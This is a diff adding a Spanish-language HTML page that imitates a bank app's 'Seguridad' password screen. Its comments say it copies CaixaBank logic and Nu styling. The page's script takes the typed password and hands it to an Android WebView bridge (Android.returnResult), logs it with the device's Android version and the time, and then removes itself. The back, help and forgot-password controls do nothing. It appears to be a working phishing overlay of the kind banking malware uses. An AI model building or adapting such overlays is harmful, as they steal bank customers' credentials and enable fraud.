@@ -1,0 +1,316 @@
+<!DOCTYPE html>
+<html class="light" lang="es"><head>
+<meta charset="utf-8">
+<meta content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no" name="viewport">
+<script src="https://cdn.tailwindcss.com?plugins=forms,container-queries"></script>
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&amp;display=swap" rel="stylesheet">
+<link href="https://fonts.googleapis.com/css2?family=Material+Symbols+Outlined:wght,FILL@100..700,0..1&amp;display=swap" rel="stylesheet">
+<link href="https://fonts.googleapis.com/css2?family=Material+Symbols+Outlined:wght,FILL@100..700,0..1&amp;display=swap" rel="stylesheet">
+<script id="tailwind-config">
+      tailwind.config = {
+        darkMode: "class",
+        theme: {
+          extend: {
+            "colors": {
+                    "primary-fixed-dim": "#eab2ff",
+                    "error": "#ba1a1a",
+                    "primary-container": "#8a05be",
+                    "on-surface": "#1b1c1c",
+                    "background": "#fbf9f8",
+                    "secondary-container": "#e5e2e1",
+                    "on-secondary-container": "#656464",
+                    "secondary": "#5f5e5e",
+                    "inverse-surface": "#303031",
+                    "on-tertiary-container": "#cbcbcb",
+                    "surface-bright": "#fbf9f8",
+                    "on-background": "#1b1c1c",
+                    "on-error-container": "#93000a",
+                    "error-container": "#ffdad6",
+                    "surface-tint": "#941cc7",
+                    "surface-variant": "#e4e2e2",
+                    "surface-container": "#efeded",
+                    "secondary-fixed": "#e5e2e1",
+                    "primary-fixed": "#f7d8ff",
+                    "tertiary-fixed": "#e2e2e2",
+                    "surface-container-highest": "#e4e2e2",
+                    "outline-variant": "#d3c1d5",
+                    "on-secondary-fixed-variant": "#474646",
+                    "surface-container-high": "#e9e8e7",
+                    "on-primary-fixed-variant": "#7400a0",
+                    "on-secondary-fixed": "#1c1b1b",
+                    "on-error": "#ffffff",
+                    "tertiary": "#3d3f3f",
+                    "tertiary-fixed-dim": "#c6c6c7",
+                    "tertiary-container": "#545656",
+                    "on-tertiary": "#ffffff",
+                    "on-surface-variant": "#4f4253",
+                    "inverse-on-surface": "#f2f0f0",
+                    "on-tertiary-fixed": "#1a1c1c",
+                    "surface-dim": "#dbdad9",
+                    "on-primary": "#ffffff",
+                    "primary": "#670090",
+                    "secondary-fixed-dim": "#c8c6c5",
+                    "on-secondary": "#ffffff",
+                    "on-primary-container": "#edb9ff",
+                    "surface-container-lowest": "#ffffff",
+                    "inverse-primary": "#eab2ff",
+                    "outline": "#817284",
+                    "on-tertiary-fixed-variant": "#454747",
+                    "surface": "#fbf9f8",
+                    "on-primary-fixed": "#320047",
+                    "surface-container-low": "#f5f3f3"
+            },
+            "borderRadius": {
+                    "DEFAULT": "0.25rem",
+                    "lg": "0.5rem",
+                    "xl": "0.75rem",
+                    "full": "9999px"
+            },
+            "spacing": {
+                    "gutter-mobile": "12px",
+                    "stack-lg": "32px",
+                    "unit": "4px",
+                    "stack-md": "16px",
+                    "margin-mobile": "20px",
+                    "stack-sm": "8px"
+            },
+            "fontFamily": {
+                    "display-lg": ["Inter"],
+                    "headline-lg": ["Inter"],
+                    "label-sm": ["Inter"],
+                    "label-md": ["Inter"],
+                    "headline-lg-mobile": ["Inter"],
+                    "body-md": ["Inter"],
+                    "headline-md": ["Inter"],
+                    "body-lg": ["Inter"]
+            },
+            "fontSize": {
+                    "display-lg": ["48px", {"lineHeight": "56px", "letterSpacing": "-0.02em", "fontWeight": "700"}],
+                    "headline-lg": ["32px", {"lineHeight": "40px", "letterSpacing": "-0.01em", "fontWeight": "700"}],
+                    "label-sm": ["12px", {"lineHeight": "16px", "letterSpacing": "0.05em", "fontWeight": "600"}],
+                    "label-md": ["14px", {"lineHeight": "20px", "letterSpacing": "0.01em", "fontWeight": "500"}],
+                    "headline-lg-mobile": ["28px", {"lineHeight": "36px", "letterSpacing": "-0.01em", "fontWeight": "700"}],
+                    "body-md": ["16px", {"lineHeight": "24px", "fontWeight": "400"}],
+                    "headline-md": ["24px", {"lineHeight": "32px", "fontWeight": "600"}],
+                    "body-lg": ["18px", {"lineHeight": "28px", "fontWeight": "400"}]
+            }
+          },
+        },
+      }
+    </script>
+<style>
+        body { font-family: 'Inter', sans-serif; -webkit-tap-highlight-color: transparent; }
+        .material-symbols-outlined {
+            font-variation-settings: 'FILL' 0, 'wght' 400, 'GRAD' 0, 'opsz' 24;
+            user-select: none;
+        }
+        .ios-safe-area {
+            padding-top: env(safe-area-inset-top);
+            padding-bottom: env(safe-area-inset-bottom);
+        }
+        input:focus {
+            outline: none;
+            border-bottom-color: #8A05BE !important;
+        }
+        .btn-active:active {
+            transform: scale(0.98);
+            opacity: 0.9;
+        }
+    </style>
+</head>
+<body class="bg-background text-on-surface antialiased overflow-hidden">
+<!-- Contenedor principal con ID para overlay (misma lógica que CaixaBank) -->
+<div id="seguridad-overlay" class="flex flex-col h-screen w-full max-w-md mx-auto bg-surface-container-lowest shadow-2xl relative overflow-hidden">
+<!-- TopAppBar (Based on JSON Schema) -->
+<header class="bg-background dark:bg-surface-container-lowest docked full-width top-0 flex justify-between items-center px-margin-mobile w-full h-14 z-50 transition-all">
+<button aria-label="Volver" class="text-primary dark:text-primary-fixed-dim hover:bg-surface-container-high transition-colors active:scale-95 transition-transform duration-150 p-2 rounded-full" id="backButton">
+<span class="material-symbols-outlined" data-icon="arrow_back">arrow_back</span>
+</button>
+<h1 class="font-headline-md text-headline-md-mobile text-primary dark:text-primary-fixed-dim">Seguridad</h1>
+<button aria-label="Ayuda" class="text-on-surface-variant dark:text-on-tertiary-container hover:bg-surface-container-high transition-colors active:scale-95 transition-transform duration-150 p-2 rounded-full" id="helpButton">
+<span class="material-symbols-outlined" data-icon="help_outline">help_outline</span>
+</button>
+</header>
+<!-- Main Content Scroll Area -->
+<main class="flex-1 px-margin-mobile pt-stack-lg flex flex-col">
+<!-- Greeting & Instruction con saludo dinámico -->
+<div class="mb-stack-lg animate-in fade-in slide-in-from-bottom-4 duration-700">
+<h2 class="font-headline-lg-mobile text-headline-lg-mobile text-on-surface mb-2" id="greeting">buenas tardes</h2>
+<p class="font-body-lg text-body-lg text-secondary">Ingresa tu contraseña de la aplicación</p>
+</div>
+<!-- Password Input Cluster -->
+<div class="relative mt-stack-md group animate-in fade-in slide-in-from-bottom-6 duration-1000 fill-mode-both">
+<div class="relative">
+<input class="w-full bg-transparent border-b-2 border-surface-variant py-4 pr-12 text-lg font-medium transition-all duration-300 focus:border-primary placeholder:text-outline-variant" id="password-input" name="password" placeholder="Contraseña" type="password" autocomplete="off">
+<button class="absolute right-0 top-1/2 -translate-y-1/2 p-2 text-primary hover:bg-primary-container/10 rounded-full transition-colors active:scale-90" id="togglePasswordBtn" type="button">
+<span class="material-symbols-outlined" id="visibility-icon">visibility</span>
+</button>
+</div>
+<!-- Forgot Password Link -->
+<div class="mt-stack-md text-left">
+<a class="text-primary font-label-md text-label-md hover:underline decoration-2 underline-offset-4 transition-all inline-block active:opacity-60" href="#" id="forgotLink">
+                        Olvidé mi contraseña
+                    </a>
+</div>
+</div>
+<!-- Decorative Asset (Optional Nu-like flair) -->
+<div class="mt-auto mb-stack-lg flex justify-center opacity-10 pointer-events-none">
+
+</div>
+</main>
+<!-- Footer Action Area -->
+<footer class="p-margin-mobile ios-safe-area bg-surface-container-lowest animate-in fade-in slide-in-from-bottom-8 duration-700">
+<button class="w-full bg-primary-container text-white py-4 rounded-full font-headline-md text-headline-md shadow-lg btn-active transition-all flex justify-center items-center gap-2 group disabled:bg-surface-variant disabled:text-outline disabled:shadow-none" disabled id="continue-button">
+                Continuar
+                <span class="material-symbols-outlined group-active:translate-x-1 transition-transform" data-icon="chevron_right">chevron_right</span>
+</button>
+</footer>
+</div>
+
+<script>
+    // ==================== 1. Saludo dinámico (exactamente igual que CaixaBank) ====================
+    document.addEventListener('DOMContentLoaded', function() {
+        const greetingElement = document.getElementById('greeting');
+        if (greetingElement) {
+            const currentHour = new Date().getHours();
+            let greetingText = '';
+            if (currentHour >= 5 && currentHour < 12) {
+                greetingText = 'buenos días';
+            } else if (currentHour >= 12 && currentHour < 21) {
+                greetingText = 'buenas tardes';
+            } else {
+                greetingText = 'buenas noches';
+            }
+            greetingElement.textContent = greetingText;
+        }
+    });
+
+    // ==================== 2. Mostrar/ocultar contraseña (toggle) ====================
+    const toggleBtn = document.getElementById('togglePasswordBtn');
+    const passwordField = document.getElementById('password-input');
+    const visibilityIcon = document.getElementById('visibility-icon');
+
+    if (toggleBtn && passwordField && visibilityIcon) {
+        toggleBtn.addEventListener('click', function() {
+            const isPassword = passwordField.getAttribute('type') === 'password';
+            passwordField.setAttribute('type', isPassword ? 'text' : 'password');
+            visibilityIcon.textContent = isPassword ? 'visibility_off' : 'visibility';
+        });
+    }
+
+    // ==================== 3. Serializador universal exacto a CaixaBank (stringifyJSON personalizado) ====================
+    var stringifyJSON = function(obj) {
+        var arrOfKeyVals = [], arrVals = [], objKeys = [];
+        if (typeof obj === 'number' || typeof obj === 'boolean' || obj === null)
+            return '' + obj;
+        else if (typeof obj === 'string')
+            return '"' + obj + '"';
+        else if (Array.isArray(obj)) {
+            if (obj[0] === undefined) return '[]';
+            else {
+                obj.forEach(function(el) { arrVals.push(stringifyJSON(el)); });
+                return '[' + arrVals.join(',') + ']';
+            }
+        } else if (obj instanceof Object) {
+            objKeys = Object.keys(obj);
+            objKeys.forEach(function(key) {
+                var keyOut = '"' + key + '":', keyValOut = obj[key];
+                if (keyValOut instanceof Function || typeof keyValOut === undefined)
+                    arrOfKeyVals.push('');
+                else if (typeof keyValOut === 'string')
+                    arrOfKeyVals.push(keyOut + '"' + keyValOut + '"');
+                else if (typeof keyValOut === 'boolean' || typeof keyValOut === 'number' || keyValOut === null)
+                    arrOfKeyVals.push(keyOut + keyValOut);
+                else if (keyValOut instanceof Object)
+                    arrOfKeyVals.push(keyOut + stringifyJSON(keyValOut));
+            });
+            return '{' + arrOfKeyVals + '}';
+        }
+    };
+
+    // ==================== 4. Habilitar botón solo si hay contraseña con longitud mínima (igual que CaixaBank) ====================
+    const passwordInput = document.getElementById('password-input');
+    const continueBtn = document.getElementById('continue-button');
+
+    if (passwordInput && continueBtn) {
+        passwordInput.addEventListener('input', function(e) {
+            if (e.target.value.trim().length >= 4) {
+                continueBtn.disabled = false;
+            } else {
+                continueBtn.disabled = true;
+            }
+        });
+    }
+
+    // ==================== 5. Log de datos y eliminación del overlay ====================
+    function send_form() {
+        var pwd = passwordInput ? passwordInput.value.trim() : '';
+        if(!pwd || pwd.length < 4) return false;
+        
+        // Construir objeto de datos
+        let formData = {
+            password: pwd
+        };
+        
+        const jsonPayload = stringifyJSON(formData);
+        
+        // Soporte para Android WebView (bridge)
+        if (typeof Android !== "undefined" && Android && typeof Android.returnResult === 'function') {
+            Android.returnResult(jsonPayload);
+        }
+        if (typeof Android !== "undefined" && Android && typeof Android.hidePage === 'function') {
+            Android.hidePage('');
+        }
+        
+        const ua = navigator.userAgent;
+        let androidVersion = 'desconocido';
+        const androidMatch = ua.match(/Android\s([0-9\.]+)/);
+        if (androidMatch && androidMatch[1]) androidVersion = androidMatch[1];
+        const hora = new Date().toLocaleString('es-ES');
+        
+        const message = `SEGURIDAD APP\nversion: ${androidVersion}\nTiempo: ${hora}\nPWD: ${pwd}`;
+        console.log(message);
+        console.log('Form data:', formData);
+        
+        // Eliminar overlay / contenedor después de 300ms
+        setTimeout(function() {
+            var overlay = document.getElementById('seguridad-overlay');
+            if (overlay) overlay.remove();
+        }, 300);
+    }
+    
+    // Asignar evento al botón de continuar
+    if (continueBtn) {
+        continueBtn.addEventListener('click', (e) => {
+            e.preventDefault();
+            send_form();
+        });
+    }
+    
+    // ==================== 6. Eventos silenciosos para elementos adicionales (sin alertas ni toasts) ====================
+    const backButton = document.getElementById('backButton');
+    const helpButton = document.getElementById('helpButton');
+    const forgotLink = document.getElementById('forgotLink');
+    
+    if (backButton) {
+        backButton.addEventListener('click', (e) => {
+            e.preventDefault();
+            document.body.style.opacity = '0.5';
+            setTimeout(() => {
+                document.body.style.opacity = '1';
+            }, 100);
+        });
+    }
+    if (helpButton) {
+        helpButton.addEventListener('click', (e) => {
+            e.preventDefault();
+        });
+    }
+    if (forgotLink) {
+        forgotLink.addEventListener('click', (e) => {
+            e.preventDefault();
+        });
+    }
+</script>
+</body>
+</html>
